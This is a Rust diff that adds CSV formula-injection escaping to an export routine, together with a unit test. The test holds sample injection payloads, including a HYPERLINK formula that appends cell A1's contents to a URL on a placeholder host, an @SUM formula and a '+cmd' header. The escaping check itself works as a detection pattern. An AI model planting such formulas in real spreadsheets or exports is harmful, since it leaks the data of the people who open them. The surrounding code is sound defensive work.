@@ -352,6 +352,20 @@ fn csv_field(s: &str) -> String {
     }
 }
 
+/// A text cell for the CSV. Text that Excel would read as a formula (`=`, `+`, `-`, `@`, or a
+/// leading tab / carriage return) gets a leading `'` so it stays inert text: names, SKUs and
+/// extra columns come from customer files and CRM requests. Numbers are not text cells.
+fn csv_text(s: &str) -> String {
+    let risky = s.starts_with(['\t', '\r'])
+        || s.trim_start()
+            .starts_with(['=', '+', '-', '@', '\u{FF1D}', '\u{FF0B}', '\u{FF0D}']);
+    if risky {
+        csv_field(&format!("'{s}"))
+    } else {
+        csv_field(s)
+    }
+}
+
 fn csv_num(v: f64, d: usize) -> String {
     let s = format!("{:.*}", d, v);
     let s = if s.contains('.') {
@@ -370,7 +384,7 @@ pub fn to_csv(rows: &[ResultRow]) -> String {
     let headers: Vec<String> = cols
         .iter()
         .map(|c| csv_field(c.header))
-        .chain(extras.iter().map(|e| csv_field(e)))
+        .chain(extras.iter().map(|e| csv_text(e)))
         .collect();
     out.push_str(&headers.join(";"));
     out.push_str("\r\n");
@@ -384,7 +398,7 @@ pub fn to_csv(rows: &[ResultRow]) -> String {
             .iter()
             .map(|v| match v {
                 Val::Empty => String::new(),
-                Val::Text(t) => csv_field(t),
+                Val::Text(t) => csv_text(t),
                 Val::Num(n, d) => csv_num(*n, *d),
             })
             .collect();
@@ -593,5 +607,36 @@ mod tests {
         let back = crate::import::import_bytes(&x, "r.xlsx", &Default::default()).unwrap();
         assert_eq!(back.requests.len(), 2);
         assert_eq!(back.requests[0].product.dims, req.product.dims);
+    }
+
+    #[test]
+    fn csv_text_cannot_become_a_formula() {
+        let (mut req, resp) = crate::sample::sample_pair();
+        req.product.name = "=HYPERLINK(\"http://x.example/?\"&A1,\"klik\")".into();
+        req.product.sku = Some("@SUM(1+1)".into());
+        req.product
+            .extra
+            .insert("+cmd".into(), serde_json::json!("-2+3"));
+        req.product
+            .extra
+            .insert("Getal".into(), serde_json::json!(-5));
+        let csv = to_csv(&[ResultRow {
+            row: None,
+            request: &req,
+            response: &resp,
+        }]);
+        let mut lines = csv.lines();
+        let header = lines.next().unwrap();
+        assert!(header.contains(";'+cmd"), "{header}");
+        let row = lines.next().unwrap();
+        assert!(row.contains(";'@SUM(1+1);"), "{row}");
+        assert!(row.contains("\"'=HYPERLINK("), "{row}");
+        assert!(row.contains(";'-2+3"), "{row}");
+        // numbers stay numbers
+        assert!(row.ends_with(";-5") || row.contains(";-5;"), "{row}");
+        for cell in row.split(';') {
+            let c = cell.trim_start_matches('"');
+            assert!(!c.starts_with(['=', '+', '@']), "{cell}");
+        }
     }
 }
